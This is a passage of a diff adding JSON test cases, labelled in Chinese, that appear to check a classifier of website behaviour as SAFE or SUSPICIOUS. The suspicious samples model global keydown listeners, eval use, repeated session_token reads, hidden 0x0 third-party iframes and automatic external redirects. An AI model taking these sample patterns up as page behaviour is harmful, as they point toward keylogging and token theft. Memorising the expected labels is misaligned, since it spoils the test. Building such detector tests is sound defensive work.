+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-076",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #76",
+    "payload": {
+      "domain": "forum-community-76.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-76.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-077",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #77",
+    "payload": {
+      "domain": "shop-portal-77.com",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "click listener on button",
+          "summary": "在 <button id=\"add-to-cart-77\"> 上註冊了 click 監聽器",
+          "evidence": {
+            "eventType": "click",
+            "targetElement": "<button id=\"btn-77\">加入購物車</button>",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/cart/item-77",
+          "summary": "向 https://shop-portal-77.com/api/cart 加入商品",
+          "evidence": {
+            "url": "https://shop-portal-77.com/api/cart",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"itemId\":77,\"qty\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-078",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #78",
+    "payload": {
+      "domain": "news-daily-78.org",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to /api/articles/feed",
+          "summary": "讀取新聞列表第 78 頁資料",
+          "evidence": {
+            "url": "https://news-daily-78.org/api/articles?page=78",
+            "method": "GET",
+            "isSameOrigin": true
+          },
+          "count": 1
+        },
+        {
+          "category": "dom-mutation",
+          "risk_level": "LOW",
+          "action": "inject DOM article card",
+          "summary": "渲染了 156 個新聞文章預覽卡片",
+          "evidence": {
+            "elementSnippet": "<article class=\"news-item\">新聞標題 #78</article>"
+          },
+          "count": 2
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-079",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #79",
+    "payload": {
+      "domain": "developer-docs-79.io",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "LOW",
+          "action": "access key \"theme_mode\"",
+          "summary": "讀取與寫入使用者介面暗黑模式設定",
+          "evidence": {
+            "key": "theme_mode",
+            "stackTrace": "at setTheme (theme.js:25)"
+          },
+          "count": 2
+        },
+        {
+          "category": "event-binding",
+          "risk_level": "LOW",
+          "action": "input listener on search bar",
+          "summary": "在文件搜尋輸入框綁定 input 事件",
+          "evidence": {
+            "eventType": "input",
+            "targetElement": "<input type=\"search\" placeholder=\"搜尋 API...\">"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SAFE-080",
+    "expected": "SAFE",
+    "description": "正常網站常態行為 #80",
+    "payload": {
+      "domain": "forum-community-80.net",
+      "events": [
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "GET to cdnjs.cloudflare.com",
+          "summary": "載入開源語法高亮外掛 prism.js",
+          "evidence": {
+            "url": "https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js",
+            "method": "GET",
+            "isSameOrigin": false
+          },
+          "count": 1
+        },
+        {
+          "category": "navigation",
+          "risk_level": "LOW",
+          "action": "internal redirect to /thread/42",
+          "summary": "點擊頁籤切換至討論區主題帖",
+          "evidence": {
+            "url": "https://forum-community-80.net/thread/42",
+            "isSameOrigin": true
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-001",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #1",
+    "payload": {
+      "domain": "unknown-utility-1.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-002",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #2",
+    "payload": {
+      "domain": "fast-tools-2.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 2 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-003",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #3",
+    "payload": {
+      "domain": "free-cloud-storage-3.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-3.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-004",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #4",
+    "payload": {
+      "domain": "video-converter-4.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-4.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-005",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #5",
+    "payload": {
+      "domain": "survey-reward-5.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-5.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-5.club/landing?ref=5",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-006",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #6",
+    "payload": {
+      "domain": "unknown-utility-6.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-007",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #7",
+    "payload": {
+      "domain": "fast-tools-7.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 7 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-008",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #8",
+    "payload": {
+      "domain": "free-cloud-storage-8.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-8.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-009",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #9",
+    "payload": {
+      "domain": "video-converter-9.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-9.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-010",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #10",
+    "payload": {
+      "domain": "survey-reward-10.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-10.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-10.club/landing?ref=10",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-011",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #11",
+    "payload": {
+      "domain": "unknown-utility-11.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-012",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #12",
+    "payload": {
+      "domain": "fast-tools-12.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 12 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-013",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #13",
+    "payload": {
+      "domain": "free-cloud-storage-13.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-13.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-014",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #14",
+    "payload": {
+      "domain": "video-converter-14.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-14.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-015",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #15",
+    "payload": {
+      "domain": "survey-reward-15.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-15.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-15.club/landing?ref=15",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-016",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #16",
+    "payload": {
+      "domain": "unknown-utility-16.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-017",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #17",
+    "payload": {
+      "domain": "fast-tools-17.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 17 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-018",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #18",
+    "payload": {
+      "domain": "free-cloud-storage-18.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-18.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-019",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #19",
+    "payload": {
+      "domain": "video-converter-19.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-19.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-020",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #20",
+    "payload": {
+      "domain": "survey-reward-20.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-20.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-20.club/landing?ref=20",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-021",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #21",
+    "payload": {
+      "domain": "unknown-utility-21.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-022",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #22",
+    "payload": {
+      "domain": "fast-tools-22.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 22 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-023",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #23",
+    "payload": {
+      "domain": "free-cloud-storage-23.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-23.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-024",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #24",
+    "payload": {
+      "domain": "video-converter-24.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-24.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-025",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #25",
+    "payload": {
+      "domain": "survey-reward-25.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-25.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-25.club/landing?ref=25",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-026",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #26",
+    "payload": {
+      "domain": "unknown-utility-26.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-027",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #27",
+    "payload": {
+      "domain": "fast-tools-27.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 27 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-028",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #28",
+    "payload": {
+      "domain": "free-cloud-storage-28.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-28.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-029",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #29",
+    "payload": {
+      "domain": "video-converter-29.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-29.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-030",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #30",
+    "payload": {
+      "domain": "survey-reward-30.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-30.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-30.club/landing?ref=30",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-031",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #31",
+    "payload": {
+      "domain": "unknown-utility-31.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-032",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #32",
+    "payload": {
+      "domain": "fast-tools-32.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 32 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-033",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #33",
+    "payload": {
+      "domain": "free-cloud-storage-33.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-33.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-034",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #34",
+    "payload": {
+      "domain": "video-converter-34.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-34.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-035",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #35",
+    "payload": {
+      "domain": "survey-reward-35.top",
+      "events": [
+        {
+          "category": "navigation",
+          "risk_level": "MEDIUM",
+          "action": "redirect to external tracker-hub-35.club",
+          "summary": "腳本在載入 3 秒後自動透過 location.href 跳轉至未知名稱的外部網域",
+          "evidence": {
+            "url": "https://tracker-hub-35.club/landing?ref=35",
+            "isSameOrigin": false,
+            "stackTrace": "at autoRedirect (landing.js:88)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-036",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #36",
+    "payload": {
+      "domain": "unknown-utility-36.xyz",
+      "events": [
+        {
+          "category": "event-binding",
+          "risk_level": "HIGH",
+          "action": "keydown listener on window/document (global)",
+          "summary": "在全域 window 上註冊了 keydown 監聽器，但目前尚未觀察到跨域發送行為",
+          "evidence": {
+            "eventType": "keydown",
+            "targetElement": "window (global)",
+            "stackTrace": "at initHotkeys (main.js:108)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-037",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #37",
+    "payload": {
+      "domain": "fast-tools-37.info",
+      "events": [
+        {
+          "category": "dynamic-execution",
+          "risk_level": "MEDIUM",
+          "action": "eval/Function dynamic execution",
+          "summary": "使用 eval() 執行了動態計算表達式",
+          "evidence": {
+            "codePreview": "var result = (function(a, b){ return a * 37 + b; })(10, 20);",
+            "stackTrace": "at calc (formula.js:33)"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-038",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #38",
+    "payload": {
+      "domain": "free-cloud-storage-38.biz",
+      "events": [
+        {
+          "category": "cookie-storage",
+          "risk_level": "MEDIUM",
+          "action": "access key \"session_token\"",
+          "summary": "腳本密集讀取了包含敏感關鍵字的 localStorage key",
+          "evidence": {
+            "key": "session_token",
+            "stackTrace": "at inspectStorage (analytics.js:77)"
+          },
+          "count": 5
+        },
+        {
+          "category": "network-request",
+          "risk_level": "LOW",
+          "action": "POST to /api/telemetry",
+          "summary": "向同源統計端點發送了不包含 token 的心跳請求",
+          "evidence": {
+            "url": "https://free-cloud-storage-38.biz/api/telemetry",
+            "method": "POST",
+            "isSameOrigin": true,
+            "bodyPreview": "{\"ping\":1}"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
+    "id": "SUSPICIOUS-039",
+    "expected": "SUSPICIOUS",
+    "description": "可疑但缺乏直接惡意證據行為 #39",
+    "payload": {
+      "domain": "video-converter-39.online",
+      "events": [
+        {
+          "category": "dom-mutation",
+          "risk_level": "MEDIUM",
+          "action": "inject script/iframe",
+          "summary": "動態插入了尺寸為 0x0 的不可見 iframe，指向未知第三方網域",
+          "evidence": {
+            "elementSnippet": "<iframe src=\"https://ad-syndication-39.cc/slot\" width=\"0\" height=\"0\" style=\"display:none\"></iframe>"
+          },
+          "count": 1
+        }
+      ]
+    }
+  },
+  {
